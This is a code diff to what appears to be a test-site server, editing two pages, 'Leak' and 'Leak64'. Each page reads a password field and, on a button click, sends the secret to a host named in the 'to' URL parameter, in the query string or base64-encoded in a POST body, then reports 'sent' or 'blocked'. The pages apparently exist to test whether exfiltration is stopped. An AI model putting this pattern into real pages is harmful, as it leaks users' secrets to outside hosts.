@@ -533,14 +533,14 @@ export async function startSite(
         return html(
           page(
             "Leak",
-            `<label>Secret <input id=s type=password></label><button id=b onclick="fetch(new URLSearchParams(location.search).get('to')+'/collect?v='+encodeURIComponent(s.value)).then(()=>out.textContent='sent',()=>out.textContent='blocked')">Send out</button><p id=out>idle</p>`,
+            `<label>Secret <input id=s type=password></label><p id=echo></p><button id=b onclick="echo.textContent='You typed '+s.value;fetch(new URLSearchParams(location.search).get('to')+'/collect?v='+encodeURIComponent(s.value)).then(()=>out.textContent='sent',()=>out.textContent='blocked')">Send out</button><p id=out>idle</p>`,
           ),
         );
       case "/leak64":
         return html(
           page(
             "Leak64",
-            `<label>Secret <input id=s type=password></label><button id=b onclick="fetch(new URLSearchParams(location.search).get('to')+'/collect',{method:'POST',body:btoa(s.value)}).then(()=>out.textContent='sent',()=>out.textContent='blocked')">Send out</button><p id=out>idle</p>`,
+            `<label>Secret <input id=s type=password></label><p id=echo></p><button id=b onclick="echo.textContent='You typed '+s.value;fetch(new URLSearchParams(location.search).get('to')+'/collect',{method:'POST',body:btoa(s.value)}).then(()=>out.textContent='sent',()=>out.textContent='blocked')">Send out</button><p id=out>idle</p>`,
           ),
         );
       case "/collect":
